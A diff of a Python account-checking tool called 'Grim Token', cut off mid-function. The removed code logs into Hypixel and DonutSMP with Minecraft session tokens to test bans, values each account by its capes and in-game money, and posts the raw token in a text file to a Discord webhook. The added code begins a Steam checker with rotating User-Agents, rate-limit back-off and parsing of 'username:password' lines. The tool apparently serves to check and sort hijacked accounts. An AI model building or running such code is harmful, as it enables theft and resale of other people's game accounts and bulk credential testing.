-        "User-Agent": f"Mozilla/5.0 (Linux; Android 14) GrimTokenApp/{APP_VERSION}",
-        "Connection": "close",
-    }
-    if headers:
-        req_headers.update(headers)
+def _next_user_agent():
+    ua = USER_AGENTS[_UA_IDX["i"] % len(USER_AGENTS)]
+    _UA_IDX["i"] += 1
+    return ua
+
+
+def _http_request(url, headers=None, data=None, method="GET", retries=HTTP_RETRIES):
     last_err = None
-    for attempt in range(1, HTTP_RETRIES + 1):
+    for attempt in range(1, max(1, retries) + 1):
+        req_headers = {
+            "User-Agent": _next_user_agent(),
+            "Accept-Language": "en-US,en;q=0.9",
+            "Connection": "close",
+        }
+        if headers:
+            req_headers.update(headers)
         req = urllib.request.Request(url, data=data, headers=req_headers, method=method)
         try:
             with urllib.request.urlopen(req, timeout=TIMEOUT_SECONDS, context=SSL_CONTEXT) as resp:
@@ -521,818 +482,77 @@ def _http_request(url, headers=None, data=None, method="GET"):
                 err_body = err.read().decode("utf-8", errors="replace")
             except Exception:
                 err_body = ""
+            if err.code == 429 and attempt < retries:
+                retry_after = err.headers.get("Retry-After") if err.headers else None
+                try:
+                    base_wait = float(retry_after) if retry_after else (1.8 * (2 ** (attempt - 1)))
+                except ValueError:
+                    base_wait = 1.8 * (2 ** (attempt - 1))
+                wait_s = min(base_wait + random.uniform(0.25, 0.9), 12.0)
+                time.sleep(wait_s)
+                continue
+            if err.code >= 500 and attempt < retries:
+                time.sleep(1.0 * attempt)
+                continue
             return err.code, err_body
         except (urllib.error.URLError, ssl.SSLError, OSError) as err:
             last_err = err
-            if attempt < HTTP_RETRIES:
-                time.sleep(0.8 * attempt)
+            if attempt < retries:
+                time.sleep(0.9 * attempt)
                 continue
-    raise LoginError(f"Network error: {getattr(last_err, 'reason', last_err)}") from None
+    raise SteamAPIError(f"Network error: {getattr(last_err, 'reason', last_err)}") from None
 
 
-def scrub_secrets(text, extra_secrets=None):
-    """Redact tokens, webhook URLs, API keys, and GitHub PATs from error messages/logs."""
-    out = str(text or "")
-    for sec in extra_secrets or []:
-        s = (sec or "").strip()
-        if len(s) >= 6 and s in out:
-            out = out.replace(s, "[REDACTED]")
-    out = re.sub(r"https?://(?:ptb\.|canary\.)?discord(?:app)?\.com/api/webhooks/\S+", "[REDACTED_WEBHOOK]", out, flags=re.I)
-    out = re.sub(r"gh[pousr]_[A-Za-z0-9_]{20,}", "[REDACTED_GH_TOKEN]", out)
-    out = re.sub(r"dsk_(?:live|test)_[A-Za-z0-9_-]{12,}", "[REDACTED_API_KEY]", out)
-    out = re.sub(r"eyJ[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}", "[REDACTED_JWT]", out)
-    return out
+# ===================== STEAM INPUT PARSER & GAMES CHECKER ENGINE =====================
+STEAMID64_RE = re.compile(r"^(7656119[0-9]{10})$")
+PROFILE_URL_RE = re.compile(r"steamcommunity\.com/profiles/(7656119[0-9]{10})", re.I)
+VANITY_URL_RE = re.compile(r"steamcommunity\.com/id/([A-Za-z0-9_-]{2,64})", re.I)
+PLAIN_VANITY_RE = re.compile(r"^[A-Za-z0-9_-]{2,64}$")
+
+_STEAM_CACHE = {}
+CACHE_TTL_SECONDS = 300.0
 
 
-def _with_query_param(url, key, val):
-    parsed = urllib.parse.urlsplit(url)
-    qs = urllib.parse.parse_qsl(parsed.query, keep_blank_values=True)
-    if not any(k == key for k, _ in qs):
-        qs.append((key, val))
-    return urllib.parse.urlunsplit((parsed.scheme, parsed.netloc, parsed.path, urllib.parse.urlencode(qs), parsed.fragment))
+def parse_steam_input(raw_input):
+    """Parse SteamID64, Profile URL, Vanity URL, or local `username:password` line format.
 
-
-def _sanitize_filename(name):
-    safe = re.sub(r"[^A-Za-z0-9_.-]+", "_", (name or "account").strip())
-    return f"{safe or 'account'}-token.txt"
-
-
-def _build_multipart_files(payload_dict, files_list=None):
-    """Build multipart/form-data body supporting 0, 1, or multiple files (files[0], files[1], ...)."""
-    boundary = f"----GrimBoundary{os.urandom(8).hex()}"
-    parts = [
-        (
-            f"--{boundary}\r\n"
-            f'Content-Disposition: form-data; name="payload_json"\r\n'
-            f"Content-Type: application/json; charset=utf-8\r\n\r\n"
-            f"{json.dumps(payload_dict, ensure_ascii=False)}\r\n"
-        ).encode("utf-8")
-    ]
-    for idx, (fname, fbytes) in enumerate(files_list or []):
-        parts.append(
-            f"--{boundary}\r\n"
-            f'Content-Disposition: form-data; name="files[{idx}]"; filename="{fname}"\r\n'
-            f"Content-Type: text/plain; charset=utf-8\r\n\r\n".encode("utf-8")
-            + fbytes
-            + b"\r\n"
-        )
-    parts.append(f"--{boundary}--\r\n".encode("utf-8"))
-    return b"".join(parts), f"multipart/form-data; boundary={boundary}"
-
-
-# ===================== DISCORD CV2 PANEL WEBHOOK ENGINE ([username-token.txt] + capes.txt) =====================
-_LAST_WEBHOOK_DEDUP = {"sig": "", "ts": 0.0}
-
-
-def send_discord_cv2_webhook(
-    webhook_url,
-    category,
-    display_name=None,
-    account_id=None,
-    token=None,
-    account_status="Authorized",
-    hyp_res=None,
-    don_res=None,
-    capes=None,
-    donut_stats=None,
-    batch_stats=None,
-    emojis=None,
-    attach_token_file=True,
-):
-    """Send aesthetic Discord Components V2 (CV2) panel with customizable emojis,
-    Minecraft face thumbnail, [username-token.txt], and capes.txt (when capes exist).
+    Passwords in `username:password` lines are recognized locally for format validation ONLY
+    and immediately discarded — never stored, logged, or transmitted.
     """
-    url = (webhook_url or "").strip()
-    if not url.startswith("http"):
-        return False, "Invalid webhook URL."
-
-    em = dict(DEFAULT_CV2_EMOJIS)
-    if isinstance(emojis, dict):
-        for k, v in emojis.items():
-            if k in em and isinstance(v, str) and v.strip():
-                em[k] = v.strip()
-
-    capes_list = capes or []
-    capes_txt = build_capes_txt_content(capes_list)
-    cape_names = [ln for ln in capes_txt.splitlines() if ln.strip()]
-
-    hyp_tag = hyp_res[0] if hyp_res else "IDLE"
-    hyp_raw = hyp_res[1] if hyp_res else "Not checked"
-    don_tag = don_res[0] if don_res else "IDLE"
-    don_raw = don_res[1] if don_res else "Not checked"
-    hyp_clean = format_ban_reason(hyp_raw, hyp_tag)
-    don_clean = format_ban_reason(don_raw, don_tag)
-
-    money_val = donut_stats.get("money_fmt", "Unavailable") if isinstance(donut_stats, dict) else "Unavailable"
-    shards_val = donut_stats.get("shards_fmt", "—") if isinstance(donut_stats, dict) else "—"
-
-    # Deduplicate rapid identical sends (6s window)
-    sig_src = f"{category}|{display_name}|{account_id}|{hyp_tag}|{don_tag}|{money_val}|{bool(token and attach_token_file)}|{batch_stats}"
-    sig_hash = hashlib.sha256(sig_src.encode("utf-8")).hexdigest()
-    now = time.time()
-    if _LAST_WEBHOOK_DEDUP["sig"] == sig_hash and (now - _LAST_WEBHOOK_DEDUP["ts"]) < 6.0:
-        return True, "Duplicate webhook skipped."
-
-    def _status_badge(tag):
-        if tag == "UNBANNED":
-            return f"{em['unbanned']} **UNBANNED**"
-        if tag == "BLOCKED":
-            return f"{em['blocked']} **BLOCKED**"
-        if tag == "BANNED":
-            return f"{em['banned']} **BANNED**"
-        if tag == "IDLE":
-            return "**NOT CHECKED**"
-        return f"{em['warning']} **{tag}**"
-
-    accent_color = 0x4F46E5
-    if hyp_tag == "UNBANNED" or don_tag == "UNBANNED":
-        accent_color = 0x10B981
-    elif hyp_tag == "BANNED" and don_tag == "BANNED":
-        accent_color = 0xEF4444
-    elif hyp_tag in ("BLOCKED", "BANNED") or don_tag in ("BLOCKED", "BANNED"):
-        accent_color = 0xF97316
-
-    raw_uuid = (account_id or "").replace("-", "")
-    avatar_url = f"https://mc-heads.net/avatar/{raw_uuid}/256" if raw_uuid else "https://mc-heads.net/avatar/Steve/256"
-
-    # Build file attachments list
-    files_to_send = []
-    attachments_meta = []
-    file_components = []
-
-    token_fname = None
-    if attach_token_file and token and display_name:
-        token_fname = _sanitize_filename(display_name)
-        token_file_bytes = (
-            f"Username: {display_name}\n"
-            f"UUID: {account_id or '—'}\n"
-            f"Hypixel: [{hyp_tag}] {hyp_raw}\n"
-            f"DonutSMP: [{don_tag}] {don_raw}\n"
-            f"Capes ({len(cape_names)}): {', '.join(cape_names) if cape_names else 'None'}\n"
-            f"Donut Money: {money_val}\n"
-            f"Checked At: {time.strftime('%Y-%m-%d %H:%M:%S UTC', time.gmtime())}\n"
-            f"----------------------------------------\n"
-            f"{token}\n"
-        ).encode("utf-8")
-        attachments_meta.append({"id": len(files_to_send), "filename": token_fname})
-        files_to_send.append((token_fname, token_file_bytes))
-        file_components.append({"type": 10, "content": f"{em['file']} `{token_fname}`"})
-        file_components.append({"type": 13, "file": {"url": f"attachment://{token_fname}"}})
-
-    if cape_names:
-        attachments_meta.append({"id": len(files_to_send), "filename": "capes.txt"})
-        files_to_send.append(("capes.txt", capes_txt.encode("utf-8")))
-        file_components.append({"type": 10, "content": f"{em['capes']} `capes.txt` ({len(cape_names)} capes)"})
-        file_components.append({"type": 13, "file": {"url": "attachment://capes.txt"}})
-
-    # Assemble short, clean, aesthetic CV2 Container children
-    cape_preview = ", ".join(cape_names[:5]) + ("..." if len(cape_names) > 5 else "") if cape_names else "None"
-    money_line = f"`{money_val}`" + (f" • `{shards_val}` shards" if shards_val not in ("—", "Unavailable") else "")
-
-    header_lines = f"### {em['title']} ɢʀɪᴍ ᴛᴏᴋᴇɴ • `{display_name or category}`\n"
-    if account_id:
-        header_lines += f"-# {category} • `{account_id}`"
-    else:
-        header_lines += f"-# {category} • {account_status}"
-
-    container_children = [
-        {
-            "type": 9,
-            "components": [
-                {"type": 10, "content": header_lines},
-            ],
-            "accessory": {
-                "type": 11,
-                "media": {"url": avatar_url},
-                "description": f"{display_name or 'Grim'} avatar",
-            },
-        }
-    ]
-
-    info_lines = []
-    if hyp_res or don_res:
-        info_lines.append(f"{em['hypixel']} **Hypixel:** {_status_badge(hyp_tag)}\n> `{hyp_clean}`")
-        info_lines.append(f"{em['donut']} **DonutSMP:** {_status_badge(don_tag)}\n> `{don_clean}`")
-    if display_name:
-        info_lines.append(f"{em['capes']} **Capes ({len(cape_names)}):** `{cape_preview}` • {em['money']} **Donut:** {money_line}")
-    if isinstance(batch_stats, dict):
-        info_lines.append(
-            f"**Batch:** `{batch_stats.get('processed', 0)}` total • "
-            f"`{batch_stats.get('success', 0)}` valid • `{batch_stats.get('failed', 0)}` failed"
-        )
-
-    if info_lines:
-        container_children.append({"type": 14, "divider": True, "spacing": 1})
-        container_children.append({"type": 10, "content": "\n".join(info_lines)})
-
-    if file_components:
-        container_children.append({"type": 14, "divider": True, "spacing": 1})
-        container_children.extend(file_components)
-
-    container_children.append(
-        {
-            "type": 10,
-            "content": f"-# {APP_TITLE} v{APP_VERSION} • {OWNER_NAME} ({OWNER_DISCORD_USER})",
-        }
-    )
-
-    cv2_payload = {
-        "username": "Grim Token",
-        "avatar_url": avatar_url,
-        "flags": 32768,  # IS_COMPONENTS_V2 (1 << 15)
-        "components": [
-            {
-                "type": 17,
-                "accent_color": accent_color,
-                "components": container_children,
-            }
-        ],
-    }
-    if attachments_meta:
-        cv2_payload["attachments"] = attachments_meta
-
-    cv2_url = _with_query_param(url, "with_components", "true")
-
-    try:
-        if files_to_send:
-            body, ct = _build_multipart_files(cv2_payload, files_to_send)
-            status, resp_body = _http_request(cv2_url, headers={"Content-Type": ct}, data=body, method="POST")
-        else:
-            body = json.dumps(cv2_payload, ensure_ascii=False).encode("utf-8")
-            status, resp_body = _http_request(cv2_url, headers={"Content-Type": "application/json"}, data=body, method="POST")
-
-        if status in (200, 204):
-            _LAST_WEBHOOK_DEDUP["sig"] = sig_hash
-            _LAST_WEBHOOK_DEDUP["ts"] = now
-            sent_label = f"CV2 + {token_fname}" if token_fname else "CV2 panel sent!"
-            return True, sent_label
-
-        # Automatic fallback if webhook endpoint rejects CV2 flag
-        fb_lines = [
-            f"### {em['title']} ɢʀɪᴍ ᴛᴏᴋᴇɴ • `{display_name or category}`",
-            f"**UUID:** `{account_id}`" if account_id else f"**Category:** `{category}`",
-        ]
-        if hyp_res or don_res:
-            fb_lines.append(f"{em['hypixel']} **Hypixel** — {_status_badge(hyp_tag)}\n> `{hyp_clean}`")
-            fb_lines.append(f"{em['donut']} **DonutSMP** — {_status_badge(don_tag)}\n> `{don_clean}`")
-        if display_name:
-            fb_lines.append(f"{em['capes']} **Capes ({len(cape_names)}):** `{', '.join(cape_names[:6]) or 'None'}`")
-            fb_lines.append(f"{em['money']} **Donut Money:** `{money_val}`")
-        fb_lines.append(f"-# Grim Token v{APP_VERSION} • {OWNER_NAME}")
-
-        fb_payload = {
-            "username": "Grim Token",
-            "avatar_url": avatar_url,
-            "content": "\n".join(fb_lines),
-        }
-        if attachments_meta:
-            fb_payload["attachments"] = attachments_meta
-            fb_body, fb_ct = _build_multipart_files(fb_payload, files_to_send)
-            fb_status, _ = _http_request(url, headers={"Content-Type": fb_ct}, data=fb_body, method="POST")
-        else:
-            fb_body = json.dumps(fb_payload, ensure_ascii=False).encode("utf-8")
-            fb_status, _ = _http_request(url, headers={"Content-Type": "application/json"}, data=fb_body, method="POST")
-
-        if fb_status in (200, 204):
-            _LAST_WEBHOOK_DEDUP["sig"] = sig_hash
-            _LAST_WEBHOOK_DEDUP["ts"] = now
-            return True, f"Sent {token_fname or 'report'} (fallback)!"
-        return False, scrub_secrets(f"Webhook HTTP {status}: {resp_body[:100]}", [url, token])
-    except LoginError as err:
-        return False, scrub_secrets(str(err), [url, token])
-
-
-# ===================== PURE PYTHON RSA =====================
-def _read_der_tlv(data, pos):
-    tag = data[pos]
-    pos += 1
-    length = data[pos]
-    pos += 1
-    if length & 0x80:
-        nbytes = length & 0x7F
-        length = int.from_bytes(data[pos:pos + nbytes], "big")
-        pos += nbytes
-    return tag, data[pos:pos + length], pos + length
-
-
-def _parse_rsa_pubkey_der(der):
-    _, seq, _ = _read_der_tlv(der, 0)
-    _, _, pos = _read_der_tlv(seq, 0)
-    _, bitstr, _ = _read_der_tlv(seq, pos)
-    _, rsa_seq, _ = _read_der_tlv(bitstr[1:], 0)
-    _, n_bytes, pos2 = _read_der_tlv(rsa_seq, 0)
-    _, e_bytes, _ = _read_der_tlv(rsa_seq, pos2)
-    return int.from_bytes(n_bytes, "big"), int.from_bytes(e_bytes, "big")
-
-
-def rsa_encrypt_pkcs1(pubkey_der, message):
-    n, e = _parse_rsa_pubkey_der(pubkey_der)
-    k = (n.bit_length() + 7) // 8
-    ps_len = k - len(message) - 3
-    ps = bytearray()
-    while len(ps) < ps_len:
-        b = os.urandom(1)[0]
-        if b != 0:
-            ps.append(b)
-    em = b"\x00\x02" + bytes(ps) + b"\x00" + message
-    return pow(int.from_bytes(em, "big"), e, n).to_bytes(k, "big")
-
-
-# ===================== MINECRAFT & DONUTSMP API ENGINE =====================
-def pack_varint(val):
-    out = bytearray()
-    val &= 0xFFFFFFFF
-    while True:
-        byte = val & 0x7F
-        val >>= 7
-        out.append(byte | (0x80 if val else 0))
-        if not val:
-            break
-    return bytes(out)
-
-
-def pack_string(s):
-    b = s.encode("utf-8")
-    return pack_varint(len(b)) + b
-
-
-def unpack_varint_buf(buf, pos):
-    num = 0
-    for i in range(5):
-        b = buf[pos]
-        pos += 1
-        num |= (b & 0x7F) << (7 * i)
-        if not (b & 0x80):
-            return num, pos
-    raise LoginError("Malformed VarInt from server.")
-
-
-def unpack_string_buf(buf, pos):
-    length, pos = unpack_varint_buf(buf, pos)
-    return buf[pos:pos + length].decode("utf-8", errors="replace"), pos + length
-
-
-def mc_server_hash(server_id, shared_secret, pubkey_der):
-    digest = hashlib.sha1(server_id.encode("ascii") + shared_secret + pubkey_der).digest()
-    val = int.from_bytes(digest, "big", signed=True)
-    return f"-{abs(val):x}" if val < 0 else f"{val:x}"
-
-
-def parse_chat_json(raw_json):
-    try:
-        obj = json.loads(raw_json)
-    except ValueError:
-        return raw_json
-    parts = []
-
-    def walk(node):
-        if isinstance(node, str):
-            parts.append(node)
-        elif isinstance(node, dict):
-            if isinstance(node.get("text"), str):
-                parts.append(node["text"])
-            if isinstance(node.get("translate"), str):
-                parts.append(node["translate"])
-            for extra in node.get("extra", []):
-                walk(extra)
-        elif isinstance(node, list):
-            for item in node:
-                walk(item)
-
-    walk(obj)
-    text = re.sub(r"§.", "", "".join(parts))
-    return " ".join(line.strip() for line in text.splitlines() if line.strip())
-
-
-def format_uuid(hex_id):
-    h = hex_id.replace("-", "")
-    if len(h) != 32:
-        raise LoginError("Profile returned a malformed UUID.")
-    return f"{h[0:8]}-{h[8:12]}-{h[12:16]}-{h[16:20]}-{h[20:32]}"
-
-
-def fetch_profile(token):
-    """Fetch Mojang profile (display name, UUID, and capes list)."""
-    status, body = _http_request(
-        PROFILE_URL,
-        headers={"Authorization": f"Bearer {token}", "Accept": "application/json"},
-    )
-    if status in (401, 403):
-        raise LoginError("Authorization rejected (invalid or expired).")
-    if status != 200:
-        raise LoginError(f"Mojang API HTTP {status}.")
-    try:
-        data = json.loads(body)
-        capes = []
-        for c in data.get("capes", []) or []:
-            if isinstance(c, dict):
-                alias = (c.get("alias") or c.get("id") or "").strip()
-                if alias:
-                    capes.append(alias)
-        return data["name"], format_uuid(data["id"]), capes
-    except (ValueError, KeyError, TypeError):
-        raise LoginError("Unexpected response from Mojang API.") from None
-
-
-# ===================== 15-SLOT DONUTSMP MULTI-API AUTO-FAILOVER ENGINE =====================
-_DONUT_SLOT_COOLDOWNS = {}
-_DONUT_LAST_ACTIVE_SLOT = {"name": "None", "slot_id": 0}
-
-
-def _parse_shorthand_number(val):
-    """Parse raw numbers or shorthand strings like '$2.8T', '17.3K', '1.5M' into float."""
-    if val is None or val == "":
-        return None
-    if isinstance(val, (int, float)):
-        return float(val)
-    s = str(val).replace(",", "").replace("$", "").strip()
-    m = re.match(r"^(-?[0-9]+(?:\.[0-9]+)?)\s*([kKmMbBtT])?$", s)
-    if not m:
-        return None
-    num = float(m.group(1))
-    suf = (m.group(2) or "").lower()
-    mult = {"k": 1e3, "m": 1e6, "b": 1e9, "t": 1e12}.get(suf, 1.0)
-    return num * mult
-
-
-def _extract_stats_from_json(obj):
-    """Extract money & shards from official DonutSMP, DonutStats.org, or custom JSON payloads."""
-    if not isinstance(obj, dict):
-        return None, None
-    # Unwrap common wrapper keys
-    candidates = [obj]
-    for k in ("result", "data", "player", "stats"):
-        sub = obj.get(k)
-        if isinstance(sub, dict):
-            candidates.append(sub)
-            if isinstance(sub.get("stats"), dict):
-                candidates.append(sub["stats"])
-
-    money_val = None
-    shards_val = None
-    for d in candidates:
-        if money_val is None:
-            for mk in ("money", "balance", "bal", "coins"):
-                if d.get(mk) is not None:
-                    money_val = _parse_shorthand_number(d.get(mk))
-                    if money_val is not None:
-                        break
-        if shards_val is None:
-            for sk in ("shards", "shard"):
-                if d.get(sk) is not None:
-                    shards_val = _parse_shorthand_number(d.get(sk))
-                    if shards_val is not None:
-                        break
-    return money_val, shards_val
-
-
-def _extract_stats_from_html(html_text):
-    """Extract money & shards from public keyless DonutSMP tracker HTML pages."""
-    if not html_text:
-        return None, None
-    # Strip HTML tags for clean text pattern matching
-    plain = re.sub(r"<[^>]+>", " ", html_text)
-    plain = " ".join(plain.split())
-    money_m = re.search(r"Money\s*[:\-]?\s*\$?\s*([0-9][0-9,\.]*\s*[kKmMbBtT]?)", plain, re.I)
-    shards_m = re.search(r"Shards?\s*[:\-]?\s*([0-9][0-9,\.]*\s*[kKmMbBtT]?)", plain, re.I)
-    money_val = _parse_shorthand_number(money_m.group(1)) if money_m else None
-    shards_val = _parse_shorthand_number(shards_m.group(1)) if shards_m else None
-    return money_val, shards_val
-
-
-_DONUT_ROTATE_IDX = {"i": 0}
-
-
-def build_donut_api_slots(pool_cfg=None):
-    """Return the built-in rotating DonutSMP API slots."""
-    return list(BUILTIN_DONUT_APIS)
-
-
-def fetch_donut_stats(username, pool_or_key=None, force_all=False):
-    """Query DonutSMP stats by rotating through BUILTIN_DONUT_APIS with 60s cooldown skipping."""
-    if not username:
-        return {"available": False, "money_raw": None, "money_fmt": "Unavailable", "shards_fmt": "—", "source": "None", "tried": 0}
-
-    slots = list(BUILTIN_DONUT_APIS)
-    if not slots:
-        return {"available": False, "money_raw": None, "money_fmt": "Unavailable", "shards_fmt": "—", "source": "No APIs", "tried": 0}
-
-    # Rotate starting slot so load is spread across APIs
-    start = _DONUT_ROTATE_IDX["i"] % len(slots)
-    ordered = slots[start:] + slots[:start]
-
-    now = time.time()
-    tried = 0
-    encoded_user = urllib.parse.quote(username)
-
-    for offset, slot in enumerate(ordered):
-        sid = slot["slot"]
-        if not force_all and now < _DONUT_SLOT_COOLDOWNS.get(sid, 0.0):
-            continue
-
-        tried += 1
-        req_url = slot["url"].replace("{user}", encoded_user).replace("{username}", encoded_user)
-
-        try:
-            status, body = _http_request(req_url, headers=slot["headers"])
-        except LoginError:
-            _DONUT_SLOT_COOLDOWNS[sid] = time.time() + DONUT_API_COOLDOWN_SEC
-            continue
-
-        if status in (401, 403, 429) or status >= 500:
-            _DONUT_SLOT_COOLDOWNS[sid] = time.time() + DONUT_API_COOLDOWN_SEC
-            continue
-        if status != 200 or not body:
-            continue
-
-        money_raw, shards_raw = None, None
-        kind = slot["kind"]
-        if kind in ("json", "auto"):
-            try:
-                obj = json.loads(body)
-                if isinstance(obj, dict) and obj.get("ok") is False:
-                    continue
-                money_raw, shards_raw = _extract_stats_from_json(obj)
-            except ValueError:
-                pass
-        if money_raw is None and kind in ("html", "auto"):
-            money_raw, shards_raw = _extract_stats_from_html(body)
-
-        if money_raw is not None:
-            _DONUT_SLOT_COOLDOWNS.pop(sid, None)
-            _DONUT_LAST_ACTIVE_SLOT["name"] = slot["name"]
-            _DONUT_LAST_ACTIVE_SLOT["slot_id"] = sid
-            _DONUT_ROTATE_IDX["i"] = (start + offset + 1) % len(slots)
-            return {
-                "available": True,
-                "money_raw": money_raw,
-                "money_fmt": format_donut_money(money_raw),
-                "shards_fmt": format_donut_money(shards_raw) if shards_raw is not None else "—",
-                "source": slot["name"],
-                "tried": tried,
-            }
-
-    return {
-        "available": False,
-        "money_raw": None,
-        "money_fmt": "Unavailable",
-        "shards_fmt": "—",
-        "source": f"All {tried} APIs unavailable",
-        "tried": tried,
-    }
-
-
-def mojang_join_server(token, raw_uuid, server_hash):
-    """Authenticate Minecraft server join with standard Java client headers to avoid Mojang WAF 403."""
-    clean_uuid = (raw_uuid or "").replace("-", "").lower()
-    payload = json.dumps({
-        "accessToken": (token or "").strip(),
-        "selectedProfile": clean_uuid,
-        "serverId": server_hash,
-    }).encode("utf-8")
-
-    # Mojang sessionserver WAF often rejects custom User-Agents with HTTP 403; use standard Java/MC headers
-    user_agents = [
-        "Java/17.0.10",
-        "Minecraft/1.21.4",
-    ]
-    last_status = 0
-    last_body = ""
-    for ua in user_agents:
-        status, body = _http_request(
-            SESSION_JOIN_URL,
-            headers={
-                "User-Agent": ua,
-                "Content-Type": "application/json; charset=utf-8",
-                "Accept": "*/*",
-                "Content-Length": str(len(payload)),
-            },
-            data=payload,
-            method="POST",
-        )
-        if status in (200, 204):
-            return
-        last_status, last_body = status, body
-        if status != 403:
-            break
-
-    # Parse exact Mojang error message so user sees the real reason (e.g. multiplayer disabled vs expired token)
-    detail = ""
-    try:
-        err_obj = json.loads(last_body or "{}")
-        err_name = err_obj.get("error", "")
-        err_msg = err_obj.get("errorMessage", "")
-        if "InsufficientPrivileges" in err_name or "multiplayer" in err_msg.lower():
-            detail = "Xbox multiplayer disabled or Mojang global ban"
-        elif "InvalidCredentials" in err_name or "Invalid token" in err_msg:
-            detail = "Token expired or revoked"
-        elif err_msg:
-            detail = err_msg[:100]
-        elif err_name:
-            detail = err_name
-    except ValueError:
-        if "cloudfront" in (last_body or "").lower() or "<html" in (last_body or "").lower():
-            detail = "IP temporarily blocked by Mojang WAF (try different network)"
-
-    msg = f"Mojang session join rejected (HTTP {last_status}: {detail})." if detail else f"Mojang session join rejected (HTTP {last_status})."
-    raise LoginError(msg)
-
-
-class MCConn:
-    def __init__(self, sock):
-        self.sock = sock
-        self.cipher = None
-        self.threshold = -1
-
-    def _recv_exact(self, n):
-        buf = bytearray()
-        while len(buf) < n:
-            chunk = self.sock.recv(n - len(buf))
-            if not chunk:
-                raise LoginError("Connection closed by server.")
-            if self.cipher:
-                chunk = self.cipher.decrypt(chunk)
-            buf.extend(chunk)
-        return bytes(buf)
-
-    def _recv_varint(self):
-        num = 0
-        for i in range(5):
-            b = self._recv_exact(1)[0]
-            num |= (b & 0x7F) << (7 * i)
-            if not (b & 0x80):
-                return num
-        raise LoginError("VarInt too big.")
-
-    def send_packet(self, packet_id, payload=b""):
-        body = pack_varint(packet_id) + payload
-        if self.threshold >= 0:
-            if len(body) >= self.threshold:
-                comp = zlib.compress(body)
-                data = pack_varint(len(body)) + comp
-            else:
-                data = pack_varint(0) + body
-        else:
-            data = body
-        packet = pack_varint(len(data)) + data
-        if self.cipher:
-            packet = self.cipher.encrypt(packet)
-        self.sock.sendall(packet)
-
-    def recv_packet(self):
-        pkt_len = self._recv_varint()
-        raw = self._recv_exact(pkt_len)
-        pos = 0
-        if self.threshold >= 0:
-            data_len, pos = unpack_varint_buf(raw, pos)
-            raw = zlib.decompress(raw[pos:]) if data_len > 0 else raw[pos:]
-            pos = 0
-        pkt_id, pos = unpack_varint_buf(raw, pos)
-        return pkt_id, raw[pos:]
-
-
-def ping_server_info(host, port):
-    t0 = time.perf_counter()
-    try:
-        sock = socket.create_connection((host, port), timeout=5)
-        sock.settimeout(5)
-    except OSError:
-        return None, None
-    conn = MCConn(sock)
-    try:
-        conn.send_packet(0x00, pack_varint(769) + pack_string(host) + struct.pack(">H", port) + pack_varint(1))
-        conn.send_packet(0x00, b"")
-        pkt_id, data = conn.recv_packet()
-        ms = int((time.perf_counter() - t0) * 1000)
-        if pkt_id == 0x00:
-            status_json, _ = unpack_string_buf(data, 0)
-            proto = json.loads(status_json).get("version", {}).get("protocol")
-            if isinstance(proto, int) and proto > 0:
-                return proto, ms
-        return None, ms
-    except Exception:
-        return None, None
-    finally:
-        try:
-            sock.close()
-        except Exception:
-            pass
-
-
-def classify_disconnect(reason):
-    low = (reason or "").lower()
-    if any(w in low for w in ("blocked", "security-block", "security alert", "suspicious activity", "compromised", "block id")):
-        return "BLOCKED"
-    if any(w in low for w in ("ban", "permanently", "temporarily", "suspended", "blacklist", "watchdog")):
-        return "BANNED"
-    if any(w in low for w in ("version", "outdated", "cannot be used", "unsupported", "recommend using")):
-        return "VERSION"
-    if any(w in low for w in ("already online", "already connected", "already logged")):
-        return "ONLINE"
-    if any(w in low for w in ("throttle", "too fast", "wait before", "try again")):
-        return "THROTTLE"
-    return "KICKED"
-
-
-def _attempt_login(host, port, name, uuid_str, token, proto):
-    raw_uuid = uuid_str.replace("-", "")
-    uuid_bytes = bytes.fromhex(raw_uuid)
-    try:
-        sock = socket.create_connection((host, port), timeout=TIMEOUT_SECONDS)
-        sock.settimeout(TIMEOUT_SECONDS)
-    except OSError as err:
-        return "ERROR", f"Could not connect: {err}"
-
-    conn = MCConn(sock)
-    try:
-        conn.send_packet(0x00, pack_varint(proto) + pack_string(host) + struct.pack(">H", port) + pack_varint(2))
-        if proto >= 764:
-            conn.send_packet(0x00, pack_string(name) + uuid_bytes)
-        else:
-            conn.send_packet(0x00, pack_string(name) + b"\x01" + uuid_bytes)
-
-        while True:
-            pkt_id, data = conn.recv_packet()
-            if pkt_id == 0x00:
-                reason_json, _ = unpack_string_buf(data, 0)
-                reason = parse_chat_json(reason_json)
-                return classify_disconnect(reason), reason
-            elif pkt_id == 0x01:
-                pos = 0
-                server_id, pos = unpack_string_buf(data, pos)
-                pub_len, pos = unpack_varint_buf(data, pos)
-                pubkey_der = data[pos:pos + pub_len]
-                pos += pub_len
-                tok_len, pos = unpack_varint_buf(data, pos)
-                verify_token = data[pos:pos + tok_len]
-
-                shared_secret = os.urandom(16)
-                mojang_join_server(token, raw_uuid, mc_server_hash(server_id, shared_secret, pubkey_der))
-                enc_secret = rsa_encrypt_pkcs1(pubkey_der, shared_secret)
-                enc_token = rsa_encrypt_pkcs1(pubkey_der, verify_token)
-                conn.send_packet(0x01, pack_varint(len(enc_secret)) + enc_secret + pack_varint(len(enc_token)) + enc_token)
-                conn.cipher = AES128CFB8(shared_secret)
-            elif pkt_id == 0x02:
-                return "UNBANNED", f"Login accepted (proto {proto})."
-            elif pkt_id == 0x03:
-                threshold, _ = unpack_varint_buf(data, 0)
-                conn.threshold = threshold
-            elif pkt_id == 0x04:
-                msg_id, _ = unpack_varint_buf(data, 0)
-                conn.send_packet(0x02, pack_varint(msg_id) + b"\x00")
-            else:
-                return "ERROR", f"Unexpected packet 0x{pkt_id:02x}"
-    except (LoginError, socket.timeout, OSError, zlib.error) as err:
-        return "ERROR", str(err)
-    finally:
-        try:
-            sock.close()
-        except Exception:
-            pass
-
-
-def smart_check_server(label, host, port, name, uuid_str, token, on_progress=None):
-    protocols = []
-    detected, ping_ms = ping_server_info(host, port)
-    if detected:
-        protocols.append(detected)
-    for p in FALLBACK_PROTOCOLS:
-        if p not in protocols:
-            protocols.append(p)
-
-    meta = f"{ping_ms}ms" if ping_ms is not None else "—"
-    last_tag, last_detail = "ERROR", "No response."
-    for proto in protocols:
-        online_retries = 0
-        throttle_retries = 0
-        while True:
-            if on_progress:
-                on_progress(f"Checking {label} (proto {proto}, {meta})...")
-            tag, detail = _attempt_login(host, port, name, uuid_str, token, proto)
-            last_tag, last_detail = tag, detail
-            if tag in ("BANNED", "BLOCKED", "UNBANNED"):
-                return tag, detail, proto, meta
-            if tag == "VERSION":
-                break
-            if tag == "ONLINE":
